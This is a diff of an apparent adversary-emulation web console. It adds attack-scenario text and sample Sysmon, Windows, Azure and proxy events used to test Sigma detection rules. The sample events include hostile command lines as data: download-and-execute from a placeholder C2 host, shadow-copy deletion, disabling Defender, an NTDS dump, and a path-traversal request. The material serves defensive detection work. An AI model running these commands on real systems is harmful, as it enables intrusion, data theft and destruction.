@@ -3,8 +3,9 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src https://fonts.gstatic.com; script-src 'unsafe-inline'; img-src 'self' data:; connect-src 'none'; base-uri 'none'; form-action 'none'; frame-ancestors 'none'">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src https://fonts.gstatic.com; script-src 'unsafe-inline'; img-src 'self' data:; connect-src 'none'; base-uri 'none'; form-action 'none'">
 <title>WETKOALA · Adversary Emulation Console</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns=%27http://www.w3.org/2000/svg%27 viewBox=%270 0 32 32%27%3E%3Cpath d=%27M16 3l11 4v8c0 7-5 12-11 14C10 27 5 22 5 15V7z%27 fill=%27%23f5a623%27/%3E%3C/svg%3E">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
@@ -352,6 +353,42 @@
   .tt-inj{font-size:13px;margin:6px 0;padding:6px 10px;border:1px dashed var(--ember);border-radius:var(--r-sm);color:var(--text)}
   .tt-q{font-size:13px;color:var(--cyan)}
   .tt-q li{margin:2px 0}
+  /* v3: your environment and exercise scorecard */
+  .orig{font-family:var(--mono);font-size:9.5px;letter-spacing:.05em;color:var(--faint);margin-left:6px;text-transform:uppercase}
+  .env-intro{font-size:13px;color:var(--muted);margin:-4px 0 12px;line-height:1.55}
+  .env-ctl{display:flex;flex-wrap:wrap;gap:8px 14px;align-items:center;margin-bottom:12px}
+  .env-ctl label{font-size:12.5px;color:var(--text);display:inline-flex;align-items:center;gap:6px;cursor:pointer}
+  .xbtn.sm{padding:6px 11px;font-size:11px}
+  .xbtn.warn:hover{border-color:var(--ember);color:var(--ember)}
+  .env-status{font-family:var(--mono);font-size:11.5px;color:var(--muted);padding:8px 11px;border:1px solid var(--line);border-radius:var(--r-sm);background:var(--panel-3);margin-bottom:12px}
+  .env-status.link{border-color:var(--amber);color:var(--text)}
+  .env-status.err{border-color:var(--ember);color:var(--ember)}
+  .env-cols{display:grid;grid-template-columns:minmax(0,1.3fr) minmax(0,1fr);gap:22px}
+  .env-grid{display:grid;gap:5px}
+  .env-row{display:grid;grid-template-columns:1fr 150px;gap:10px;align-items:center;font-size:12.5px;padding:4px 0;border-bottom:1px solid var(--line-soft)}
+  .env-row small{display:block;color:var(--faint);font-family:var(--mono);font-size:10px}
+  .env-row select,.sc-row select,.sc-row input{background:var(--ink);border:1px solid var(--line);color:var(--text);border-radius:6px;padding:5px 7px;font-family:var(--mono);font-size:11.5px;min-width:0}
+  .env-row select:disabled{opacity:.6}
+  .env-row select[data-v="2"]{border-color:var(--jade)} .env-row select[data-v="1"]{border-color:var(--amber)} .env-row select[data-v="0"]{border-color:var(--ember)}
+  details.env-more summary{cursor:pointer;font-family:var(--mono);font-size:11px;color:var(--muted);margin:10px 0 6px}
+  .sc-sum{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:12px}
+  .sc-stat{background:var(--panel-3);border:1px solid var(--line);border-radius:var(--r-sm);padding:8px 13px;min-width:118px}
+  .sc-stat b{display:block;font-family:var(--mono);font-size:17px;color:var(--text)}
+  .sc-stat span{font-family:var(--mono);font-size:9.5px;letter-spacing:.08em;text-transform:uppercase;color:var(--faint)}
+  .sc-table{display:grid;gap:6px;margin-top:12px;overflow-x:auto}
+  .sc-row{display:grid;grid-template-columns:34px minmax(170px,1.4fr) minmax(170px,1fr) minmax(170px,1fr) 78px;gap:10px;align-items:start;padding:9px 10px;border:1px solid var(--line);border-left:3px solid var(--line);border-radius:var(--r-sm);background:var(--panel-2);min-width:720px}
+  .sc-row.det{border-left-color:var(--jade)} .sc-row.miss{border-left-color:var(--ember)} .sc-row.part{border-left-color:var(--amber)}
+  .sc-head{background:none;border:none;font-family:var(--mono);font-size:9.5px;letter-spacing:.08em;text-transform:uppercase;color:var(--faint);padding:0 10px}
+  .sc-n{font-family:var(--mono);font-size:12px;color:var(--amber);padding-top:5px}
+  .sc-t{font-size:12.5px;line-height:1.4} .sc-t b{font-family:var(--mono);font-size:11.5px;color:var(--cyan);margin-right:4px}
+  .sc-t small{display:block;color:var(--faint);font-size:11px;margin-top:2px}
+  .sc-side{display:grid;gap:5px}
+  .sc-time{display:flex;gap:4px} .sc-time input{flex:1}
+  .sc-now{font-family:var(--mono);font-size:10px;background:var(--panel-3);border:1px solid var(--line);color:var(--muted);border-radius:6px;padding:0 7px;cursor:pointer}
+  .sc-now:hover{color:var(--cyan);border-color:var(--cyan)}
+  .sc-ttd{font-family:var(--mono);font-size:12px;color:var(--text);padding-top:5px}
+  .sc-notes{grid-column:2 / -1;display:grid;grid-template-columns:1fr 1fr;gap:8px}
+  @media(max-width:900px){.env-cols{grid-template-columns:1fr}}
   @media(max-width:620px){.tt-row{grid-template-columns:1fr}.reglist li,.envlist div{grid-template-columns:1fr}}
 </style>
 </head>
@@ -772,7 +809,7 @@ const ARCH={
   sum:"Operators research staff on professional networks, call the IT help desk posing as an employee, and talk their way into an MFA reset. From the identity provider they pivot through SSO into SaaS and cloud consoles, steal data, and sometimes deploy ransomware against the hypervisor estate.",
   tools:["rmm","tunnel","adrecon","rclone"],
   phases:[
-   {n:"Targeting",s:[{t:"T1593.001",a:"Map help-desk staff, IT admins and new hires from professional profiles."},{t:"T1591.004",a:"Identify who can reset MFA and who holds {idp} admin rights."},{t:"T1583.001",a:"Register lookalike SSO and help-desk domains for follow-up phishing.",p:.7}]},
+   {n:"Targeting",s:[{t:"T1593.001",a:"Map help-desk staff, IT admins and new hires from professional profiles."},{t:"T1591.004",a:"Identify who can reset MFA and who holds admin rights in {idp}."},{t:"T1583.001",a:"Register lookalike SSO and help-desk domains for follow-up phishing.",p:.7}]},
    {n:"Identity compromise",s:[{t:"T1566.004",a:"Call the help desk as an employee and request an MFA reset."},{t:"T1684.001",a:"Impersonate the employee with details from public profiles and leaked HR data."},{t:"T1621",a:"Spam push prompts on a second account until one is approved.",p:.5,alt:["T1111"]}]},
    {n:"Persistence in the identity layer",s:[{t:"T1556.006",a:"Register an attacker-controlled authenticator on the account."},{t:"T1098.005",a:"Register an attacker device to satisfy device-based Conditional Access.",p:.7},{t:"T1078.004",a:"Sign in to {idp} from operator infrastructure as the employee."},{t:"T1098.003",a:"Escalate to a privileged directory role via a second help-desk call or misconfiguration.",p:.7},{t:"T1556.009",a:"Exclude the controlled accounts from Conditional Access.",ms:4,p:.6},{t:"T1484.002",a:"Add a federated identity provider so forged tokens are trusted.",ms:5,p:.5}]},
    {n:"Discovery across SaaS",s:[{t:"T1087.004",a:"Enumerate users, groups, and privileged roles in {idp}."},{t:"T1538",a:"Browse admin consoles to learn the environment."},{t:"T1021.007",a:"Use SSO to move into {saas} and cloud consoles."}]},
@@ -796,7 +833,7 @@ const ARCH={
   sum:"A financially-motivated crew buys infostealer logs harvested from a contractor's personal device, signs straight into a cloud data warehouse that lacks MFA, bulk-exports customer records, and extorts the victim without ever touching an endpoint.",
   tools:["dataexport","rclone"],
   phases:[
-   {n:"Access acquisition",s:[{t:"T1597.002",a:"Buy infostealer logs that include {saas} credentials."},{t:"T1555.003",a:"(Upstream) stealer malware harvested saved browser passwords from a contractor laptop."}]},
+   {n:"Access acquisition",s:[{t:"T1597.002",a:"Buy infostealer logs that include credentials for {saas}."},{t:"T1555.003",a:"(Upstream) stealer malware harvested saved browser passwords from a contractor laptop."}]},
    {n:"Sign-in",s:[{t:"T1078.004",a:"Sign in to {saas} with a service user that has no MFA."},{t:"T1059.009",a:"Drive the platform with its CLI/API from VPS infrastructure."}]},
    {n:"Discovery",s:[{t:"T1087.004",a:"List users, roles and network policies."},{t:"T1619",a:"Enumerate stages, shares and storage objects.",alt:["T1526"]}]},
    {n:"Bulk collection",s:[{t:"T1213.006",a:"Run large SELECT exports against tables containing {jewel}."},{t:"T1119",a:"Script the export of every table matching keywords."},{t:"T1530",a:"Copy staged exports out of cloud storage."}]},
@@ -807,7 +844,7 @@ const ARCH={
   sum:"A ransomware affiliate enters through a VPN account without MFA, uses legitimate RMM tooling, blinds EDR with a signed-but-vulnerable driver, steals data with Rclone, then encrypts both Windows servers and the ESXi hypervisors so recovery takes weeks.",
   tools:["rmm","adrecon","impacket","mimikatz","rclone","archiver","byovd"],
   phases:[
-   {n:"Initial access",s:[{t:"T1110.003",a:"Password-spray the {edge} VPN portal.",p:.5},{t:"T1133",a:"Log in to {edge} with a valid account lacking MFA.",alt:["T1190"]},{t:"T1219",a:"Install a remote-access tool as backup access."}]},
+   {n:"Initial access",s:[{t:"T1110.003",a:"Password-spray the login page of {edge}.",p:.5},{t:"T1133",a:"Log in to {edge} with a valid account lacking MFA.",alt:["T1190"]},{t:"T1219",a:"Install a remote-access tool as backup access."}]},
    {n:"Discovery & credentials",s:[{t:"T1087.002",a:"Run AD reconnaissance to find admins and backup servers."},{t:"T1482",a:"Enumerate domain trusts."},{t:"T1046",a:"Scan for RDP, SMB, and ESXi management ports."},{t:"T1003.001",a:"Dump LSASS on {srv}."},{t:"T1558.003",a:"Kerberoast service accounts.",p:.6}]},
    {n:"Defense impairment",s:[{t:"T1543.003",a:"Install a known-vulnerable signed kernel driver as a service."},{t:"T1068",a:"Use the driver to gain kernel access."},{t:"T1685",a:"Terminate EDR processes from the kernel."}]},
    {n:"Lateral movement",s:[{t:"T1021.001",a:"RDP between servers with stolen admin credentials."},{t:"T1021.002",a:"Push tools over admin shares.",alt:["T1550.002"]},{t:"T1570",a:"Stage the encryptor on a file share for distribution."}]},
@@ -819,8 +856,8 @@ const ARCH={
   sum:"A phishing-as-a-service kit proxies the real sign-in page, stealing the session cookie and bypassing MFA. The operator hides replies with inbox rules, studies invoice threads, and redirects a large payment to a mule account. The mailbox is then used to phish partners.",
   tools:["phishkit"],
   phases:[
-   {n:"Lure",s:[{t:"T1583.001",a:"Register a lookalike {idp} domain behind a CAPTCHA."},{t:"T1566.002",a:"Email finance staff a shared-document lure."}]},
-   {n:"Session theft",s:[{t:"T1557",a:"Proxy the real {idp} login through a reverse proxy."},{t:"T1539",a:"Capture the post-MFA session cookie."},{t:"T1550.004",a:"Replay the cookie from operator infrastructure."}]},
+   {n:"Lure",s:[{t:"T1583.001",a:"Register a domain that imitates the sign-in page of {idp}, hidden behind a CAPTCHA."},{t:"T1566.002",a:"Email finance staff a shared-document lure."}]},
+   {n:"Session theft",s:[{t:"T1557",a:"Proxy the real sign-in page of {idp} through a reverse proxy."},{t:"T1539",a:"Capture the post-MFA session cookie."},{t:"T1550.004",a:"Replay the cookie from operator infrastructure."}]},
    {n:"Mailbox foothold",s:[{t:"T1564.008",a:"Create inbox rules that move replies from the bank and vendor to RSS Feeds."},{t:"T1114.003",a:"Forward invoice-related mail to an external address.",p:.5},{t:"T1098.002",a:"Grant a second account delegate access.",p:.4},{t:"T1528",a:"Have the user consent to a mail-reading OAuth app for persistence.",ms:3,p:.4}]},
    {n:"Reconnaissance in mail",s:[{t:"T1087.003",a:"Pull the global address list."},{t:"T1114.002",a:"Read payment threads to learn approval patterns."}]},
    {n:"Fraud & spread",s:[{t:"T1684.001",a:"Reply in-thread as the vendor's contact with new bank details."},{t:"T1657",a:"Redirect a pending payment to a mule account."},{t:"T1534",a:"Phish partners from the trusted mailbox."}]}
@@ -1916,6 +1953,177 @@ selection_net:
 };
 function detProfile(id){return DET[id]||null;}
 
+/* ============ Sample events for every packaged detection ============
+   tp = events the rule should fire on; nm = a benign "near miss" that looks similar but should stay quiet.
+   burst (correlation rules only): copies of tp generated inside the rule's timespan, cycling the listed values.
+   Placeholders: {H} host prefix, {D} domain, {U} user, {C2} C2 domain, {IP} external IP, {EXT} ransom extension,
+   {HEX32} a fresh 32-char hex label, {N} the copy number. All names and addresses are reserved/documentation values.
+   tools/test/sigma_events.py executes every Sigma rule against these events: tp must match, nm must not. */
+const EV_ENV={
+  "windows/process_creation":{EventID:1,Channel:"Microsoft-Windows-Sysmon/Operational"},
+  "windows/file_event":{EventID:11,Channel:"Microsoft-Windows-Sysmon/Operational"},
+  "windows/registry_set":{EventID:13,Channel:"Microsoft-Windows-Sysmon/Operational",EventType:"SetValue"},
+  "windows/create_remote_thread":{EventID:8,Channel:"Microsoft-Windows-Sysmon/Operational"},
+  "windows/process_access":{EventID:10,Channel:"Microsoft-Windows-Sysmon/Operational"},
+  "windows/driver_load":{EventID:6,Channel:"Microsoft-Windows-Sysmon/Operational"},
+  "windows/image_load":{EventID:7,Channel:"Microsoft-Windows-Sysmon/Operational"},
+  "windows/ps_script":{EventID:4104,Channel:"Microsoft-Windows-PowerShell/Operational"},
+  "windows/security":{Channel:"Security"},
+  "windows/system":{Channel:"System"},
+  "azure/auditlogs":{Category:"AuditLogs"},
+  "azure/signinlogs":{Category:"SignInLogs",AppDisplayName:"Office 365 Exchange Online"},
+  "m365/exchange":{Workload:"Exchange",RecordType:"ExchangeAdmin"},
+  "aws/cloudtrail":{awsRegion:"us-east-1",eventType:"AwsApiCall"},
+  "esxi/vobd":{},"esxi/shell":{},"linux/process_creation":{},
+  "proxy":{},"firewall":{},"dns":{},"webserver":{}
+};
+const EVT={
+ "T1566.001":{tp:[{Image:"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",TargetFilename:"C:\\Users\\{U}\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\Q3K1\\Q3_Budget_Review.iso"}],
+  nm:[{Image:"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",TargetFilename:"C:\\Users\\{U}\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\Q3K1\\Q3_Budget_Review.pdf"}]},
+ "T1204.002":{tp:[{ParentImage:"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",Image:"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",CommandLine:"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA"}],
+  nm:[{ParentImage:"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",Image:"C:\\Windows\\splwow64.exe",CommandLine:"C:\\Windows\\splwow64.exe 12288"}]},
+ "T1059.001":{tp:[{ScriptBlockText:"$w=New-Object Net.WebClient;IEX ($w.DownloadString('https://{C2}/s.ps1'))"}],
+  nm:[{ScriptBlockText:"Get-ChildItem -Path C:\\Logs -Filter *.log | Where-Object LastWriteTime -lt (Get-Date).AddDays(-30) | Remove-Item"}]},
+ "T1053.005":{tp:[{EventID:4698,SubjectUserName:"{U}",TaskName:"\\OneDriveStandaloneUpdate",TaskContent:"<Exec><Command>C:\\ProgramData\\Update\\OneDriveUpdate.exe</Command></Exec>"}],
+  nm:[{EventID:4698,SubjectUserName:"SYSTEM",TaskName:"\\GoogleUpdateTaskMachineUA",TaskContent:"<Exec><Command>C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe</Command><Arguments>/ua /installsource scheduler</Arguments></Exec>"}]},
+ "T1547.001":{tp:[{Image:"C:\\Users\\Public\\Libraries\\sync.exe",TargetObject:"HKU\\S-1-5-21-1004336348-1177238915-682003330-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveSync",Details:"C:\\Users\\Public\\Libraries\\sync.exe"}],
+  nm:[{Image:"C:\\Program Files\\WindowsApps\\MSTeams\\ms-teams.exe",TargetObject:"HKU\\S-1-5-21-1004336348-1177238915-682003330-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\ms-teams",Details:"C:\\Program Files\\WindowsApps\\MSTeams\\ms-teams.exe --autostart"}]},
+ "T1055":{tp:[{SourceImage:"C:\\Users\\Public\\Libraries\\sync.exe",TargetImage:"C:\\Windows\\explorer.exe",StartFunction:"LoadLibraryW"}],
+  nm:[{SourceImage:"C:\\Program Files\\NVDA\\nvda.exe",TargetImage:"C:\\Windows\\explorer.exe",StartFunction:"LoadLibraryW"}]},
+ "T1003.001":{tp:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\pd64.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1fffff"}],
+  nm:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\perfhelper.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1000"}]},
+ "T1003.003":{tp:[{Image:"C:\\Windows\\System32\\ntdsutil.exe",CommandLine:"ntdsutil.exe \"ac i ntds\" \"ifm\" \"create full C:\\ProgramData\\ifm\" q q"}],
+  nm:[{Image:"C:\\Windows\\System32\\vssadmin.exe",CommandLine:"vssadmin.exe list shadows"}]},
+ "T1558.003":{tp:[{EventID:4769,TargetUserName:"{U}@{D}",ServiceName:"svc_sql",TicketEncryptionType:"0x17",IpAddress:"::ffff:10.20.4.31",Status:"0x0"}],
+  burst:{ServiceName:["svc_sql","svc_backup","svc_web","svc_sharepoint","svc_reporting","svc_crm","svc_ftp","svc_monitor","svc_print","svc_batch","svc_etl","svc_scan"]},
+  nm:[{EventID:4769,TargetUserName:"{U}@{D}",ServiceName:"svc_sql",TicketEncryptionType:"0x12",IpAddress:"::ffff:10.20.4.31",Status:"0x0"}]},
+ "T1021.001":{tp:[{EventID:4624,LogonType:10,TargetUserName:"{U}",WorkstationName:"{H}-WKS-07",IpAddress:"10.20.6.41"}],
+  nm:[{EventID:4624,LogonType:10,TargetUserName:"adm_{U}",WorkstationName:"PAW-ADM-02",IpAddress:"10.20.1.12"}]},
+ "T1021.002":{tp:[{EventID:5145,SubjectUserName:"{U}",ShareName:"\\\\*\\ADMIN$",RelativeTargetName:"Temp\\svcupd.exe",IpAddress:"10.20.6.41"}],
+  nm:[{EventID:5145,SubjectUserName:"{U}",ShareName:"\\\\*\\SYSVOL",RelativeTargetName:"{D}\\scripts\\logon.bat",IpAddress:"10.20.6.41"}]},
+ "T1550.002":{tp:[{EventID:4624,LogonType:9,LogonProcessName:"seclogo",AuthenticationPackageName:"Negotiate",TargetUserName:"{U}"}],
+  nm:[{EventID:4624,LogonType:3,LogonProcessName:"NtLmSsp",AuthenticationPackageName:"NTLM",TargetUserName:"{U}"}]},
+ "T1047":{tp:[{ParentImage:"C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",Image:"C:\\Windows\\System32\\cmd.exe",CommandLine:"cmd.exe /Q /c whoami 1> \\\\127.0.0.1\\ADMIN$\\__1702551 2>&1"}],
+  nm:[{ParentImage:"C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",Image:"C:\\Windows\\System32\\msiexec.exe",CommandLine:"msiexec.exe /i C:\\Windows\\Temp\\agent.msi /qn"}]},
+ "T1021.006":{tp:[{ParentImage:"C:\\Windows\\System32\\wsmprovhost.exe",Image:"C:\\Windows\\System32\\certutil.exe",CommandLine:"certutil.exe -decode C:\\ProgramData\\a.b64 C:\\ProgramData\\a.exe"}],
+  nm:[{ParentImage:"C:\\Windows\\System32\\wsmprovhost.exe",Image:"C:\\Windows\\System32\\gpupdate.exe",CommandLine:"gpupdate.exe /target:computer"}]},
+ "T1543.003":{tp:[{EventID:7045,Provider_Name:"Service Control Manager",ServiceName:"RTCore64",ImagePath:"C:\\Users\\Public\\RTCore64.sys",ServiceType:"kernel mode driver",StartType:"demand start"}],
+  nm:[{EventID:7045,Provider_Name:"Service Control Manager",ServiceName:"nvlddmkm",ImagePath:"\\SystemRoot\\System32\\drivers\\nvlddmkm.sys",ServiceType:"kernel mode driver",StartType:"demand start"}]},
+ "T1068":{tp:[{ImageLoaded:"C:\\ProgramData\\Drv\\RTCore64.sys",Signed:"true",Signature:"Micro-Star Int'l Co. Ltd."}],
+  nm:[{ImageLoaded:"C:\\Windows\\System32\\drivers\\iaStorVD.sys",Signed:"true",Signature:"Intel Corporation"}]},
+ "T1685":{tp:[{Image:"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",CommandLine:"powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true"}],
+  nm:[{Image:"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",CommandLine:"powershell.exe Get-MpPreference | Select-Object DisableRealtimeMonitoring"}]},
+ "T1685.005":{tp:[{EventID:1102,SubjectUserName:"{U}"}],
+  nm:[{EventID:4719,SubjectUserName:"{U}",CategoryId:"%%8274"}]},
+ "T1490":{tp:[{Image:"C:\\Windows\\System32\\vssadmin.exe",CommandLine:"vssadmin.exe delete shadows /all /quiet"}],
+  nm:[{Image:"C:\\Windows\\System32\\vssadmin.exe",CommandLine:"vssadmin.exe list shadows"}]},
+ "T1489":{tp:[{Image:"C:\\Windows\\System32\\net.exe",CommandLine:"net.exe stop MSSQLSERVER /y"}],
+  nm:[{Image:"C:\\Windows\\System32\\net.exe",CommandLine:"net.exe start MSSQLSERVER"}]},
+ "T1486":{tp:[{Image:"C:\\ProgramData\\svc\\lock.exe",TargetFilename:"\\\\{H}-FS-01\\Finance\\Q{N}\\ledger_{N}.xlsx.{EXT}"}],burst:{},
+  nm:[{Image:"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",TargetFilename:"\\\\{H}-FS-01\\Finance\\Q3\\ledger.xlsx"}]},
+ "T1560.001":{tp:[{Image:"C:\\Program Files\\7-Zip\\7z.exe",CommandLine:"7z.exe a -tzip -pTr41ning -mhe=on C:\\ProgramData\\out\\src.zip \\\\{H}-FS-01\\Engineering"}],
+  nm:[{Image:"C:\\Program Files\\7-Zip\\7z.exe",CommandLine:"7z.exe x C:\\Users\\{U}\\Downloads\\drivers.zip -oC:\\Temp\\drivers"}]},
+ "T1567.002":{tp:[{"c-useragent":"rclone/v1.68.2","cs-method":"PUT","cs-bytes":52428800,"cs-host":"storage.{C2}",src_ip:"10.20.4.15"}],
+  nm:[{"c-useragent":"Microsoft SkyDriveSync 24.201.1006.0005","cs-method":"PUT","cs-bytes":2048000,"cs-host":"files.example.com",src_ip:"10.20.6.41"}]},
+ "T1041":{tp:[{action:"allow",src_ip:"10.20.4.15",dst_ip:"{IP}",dst_port:443,bytes_out:734003200}],
+  nm:[{action:"allow",src_ip:"10.20.4.15",dst_ip:"203.0.113.80",dst_port:443,bytes_out:18200000}]},
+ "T1071.004":{tp:[{src_ip:"10.20.6.41",query:"{HEX32}.{C2}",query_type:"TXT"}],burst:{},
+  nm:[{src_ip:"10.20.6.41",query:"login.microsoftonline.com",query_type:"A"}]},
+ "T1105":{tp:[{Image:"C:\\Windows\\System32\\certutil.exe",CommandLine:"certutil.exe -urlcache -split -f http://{C2}/a.bin C:\\ProgramData\\a.bin"}],
+  nm:[{Image:"C:\\Windows\\System32\\certutil.exe",CommandLine:"certutil.exe -verify C:\\Certs\\root.cer"}]},
+ "T1219":{tp:[{Image:"C:\\Users\\{U}\\Downloads\\AnyDesk.exe",CommandLine:"\"C:\\Users\\{U}\\Downloads\\AnyDesk.exe\" --start-with-win --silent"}],
+  nm:[{Image:"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe",CommandLine:"\"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe\" --service"}]},
+ "T1572":{tp:[{Image:"C:\\ProgramData\\cf\\cloudflared.exe",CommandLine:"cloudflared.exe tunnel --url rdp://localhost:3389"}],
+  nm:[{Image:"C:\\Windows\\System32\\OpenSSH\\ssh.exe",CommandLine:"ssh.exe {U}@bastion.{D}"}]},
+ "T1090.001":{tp:[{Image:"C:\\Windows\\System32\\netsh.exe",CommandLine:"netsh interface portproxy add v4tov4 listenport=8443 connectaddress=10.20.4.15 connectport=3389"}],
+  nm:[{Image:"C:\\Windows\\System32\\netsh.exe",CommandLine:"netsh interface portproxy show all"}]},
+ "T1505.003":{tp:[{ParentImage:"C:\\Windows\\System32\\inetsrv\\w3wp.exe",Image:"C:\\Windows\\System32\\whoami.exe",CommandLine:"whoami.exe /all"}],
+  nm:[{ParentImage:"C:\\Windows\\System32\\inetsrv\\w3wp.exe",Image:"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",CommandLine:"csc.exe /noconfig @C:\\Windows\\Temp\\x1y2.cmdline"}]},
+ "T1190":{tp:[{"c-ip":"{IP}","cs-method":"GET","cs-uri-stem":"/download","cs-uri-query":"file=../../../../etc/passwd","sc-status":200}],
+  nm:[{"c-ip":"198.51.100.23","cs-method":"GET","cs-uri-stem":"/reports","cs-uri-query":"page=2&sort=asc","sc-status":200}]},
+ "T1087.002":{tp:[{Image:"C:\\ProgramData\\AdFind.exe",CommandLine:"AdFind.exe -f \"objectcategory=computer\" -csv name operatingSystem"}],
+  nm:[{Image:"C:\\Windows\\System32\\net.exe",CommandLine:"net.exe group \"Domain Admins\""}]},
+ "T1482":{tp:[{Image:"C:\\Windows\\System32\\nltest.exe",CommandLine:"nltest.exe /domain_trusts /all_trusts"}],
+  nm:[{Image:"C:\\Windows\\System32\\nltest.exe",CommandLine:"nltest.exe /sc_query:{D}"}]},
+ "T1574.001":{tp:[{Image:"C:\\ProgramData\\Update\\vlc.exe",ImageLoaded:"C:\\ProgramData\\Update\\libvlc.dll",Signed:"false"}],
+  nm:[{Image:"C:\\ProgramData\\Update\\vlc.exe",ImageLoaded:"C:\\ProgramData\\Update\\libvlc.dll",Signed:"true"}]},
+ "T1136.001":{tp:[{EventID:4720,SubjectUserName:"{U}",TargetUserName:"svc_backup2"}],
+  nm:[{EventID:4722,SubjectUserName:"{U}",TargetUserName:"svc_backup2"}]},
+ "T1136.002":{tp:[{EventID:4728,SubjectUserName:"{U}",TargetUserName:"Domain Admins",MemberName:"CN=svc_backup2,OU=Service,DC=corp"}],
+  nm:[{EventID:4728,SubjectUserName:"{U}",TargetUserName:"Marketing Staff",MemberName:"CN=new.hire,OU=Users,DC=corp"}]},
+ "T1484.001":{tp:[{EventID:5136,SubjectUserName:"{U}",ObjectClass:"groupPolicyContainer",AttributeLDAPDisplayName:"gPCMachineExtensionNames"}],
+  nm:[{EventID:5136,SubjectUserName:"{U}",ObjectClass:"groupPolicyContainer",AttributeLDAPDisplayName:"description"}]},
+ "T1556.006":{tp:[{"properties.message":"User registered security info",InitiatedBy:"{U}@{D}"}],nm:[{"properties.message":"User started security info registration",InitiatedBy:"{U}@{D}"}]},
+ "T1098.003":{tp:[{"properties.message":"Add member to role",InitiatedBy:"{U}@{D}",TargetRole:"Global Administrator"}],nm:[{"properties.message":"Remove member from role",InitiatedBy:"{U}@{D}",TargetRole:"Global Administrator"}]},
+ "T1098.005":{tp:[{"properties.message":"Register device",InitiatedBy:"{U}@{D}"}],nm:[{"properties.message":"Update device",InitiatedBy:"{U}@{D}"}]},
+ "T1556.009":{tp:[{"properties.message":"Update conditional access policy",InitiatedBy:"{U}@{D}"}],nm:[{"properties.message":"Add conditional access policy",InitiatedBy:"{U}@{D}"}]},
+ "T1484.002":{tp:[{"properties.message":"Set domain authentication",InitiatedBy:"{U}@{D}"}],nm:[{"properties.message":"Verify domain",InitiatedBy:"{U}@{D}"}]},
+ "T1528":{tp:[{"properties.message":"Consent to application",InitiatedBy:"{U}@{D}",TargetApp:"Mail Archiver Pro"}],nm:[{"properties.message":"Add application",InitiatedBy:"{U}@{D}",TargetApp:"Mail Archiver Pro"}]},
+ "T1098.001":{tp:[{"properties.message":"Add service principal credentials",InitiatedBy:"{U}@{D}"}],nm:[{"properties.message":"Remove service principal credentials",InitiatedBy:"{U}@{D}"}]},
+ "T1621":{tp:[{ResultType:500121,UserPrincipalName:"{U}@{D}",IPAddress:"{IP}"}],burst:{},
+  nm:[{ResultType:0,UserPrincipalName:"{U}@{D}",IPAddress:"10.20.6.41"}]},
+ "T1110.003":{tp:[{ResultType:50126,UserPrincipalName:"user{N}@{D}",IPAddress:"{IP}"}],burst:{},
+  nm:[{ResultType:0,UserPrincipalName:"{U}@{D}",IPAddress:"10.20.6.41"}]},
+ "T1564.008":{tp:[{Operation:"New-InboxRule",UserId:"{U}@{D}",Parameters:"-Name . -SubjectContainsWords invoice,payment -MoveToFolder RSS Feeds -MarkAsRead True"}],
+  nm:[{Operation:"New-InboxRule",UserId:"{U}@{D}",Parameters:"-Name Newsletters -From news@vendor.example -MoveToFolder Newsletters"}]},
+ "T1114.003":{tp:[{Operation:"Set-Mailbox",UserId:"{U}@{D}",Parameters:"-Identity {U} -ForwardingSmtpAddress smtp:archive@mail-relay.example -DeliverToMailboxAndForward True"}],
+  nm:[{Operation:"Set-Mailbox",UserId:"{U}@{D}",Parameters:"-Identity {U} -ProhibitSendQuota 49GB"}]},
+ "T1098.002":{tp:[{Operation:"Add-MailboxPermission",UserId:"{U}@{D}",Parameters:"-Identity cfo -User {U} -AccessRights FullAccess -InheritanceType All"}],
+  nm:[{Operation:"Add-MailboxPermission",UserId:"{U}@{D}",Parameters:"-Identity cfo -User {U} -AccessRights ReadPermission"}]},
+ "T1685.002":{tp:[{eventSource:"cloudtrail.amazonaws.com",eventName:"StopLogging",sourceIPAddress:"{IP}",userIdentity_arn:"arn:aws:iam::111122223333:user/ci-deploy"}],
+  nm:[{eventSource:"cloudtrail.amazonaws.com",eventName:"DescribeTrails",sourceIPAddress:"{IP}",userIdentity_arn:"arn:aws:iam::111122223333:user/ci-deploy"}]},
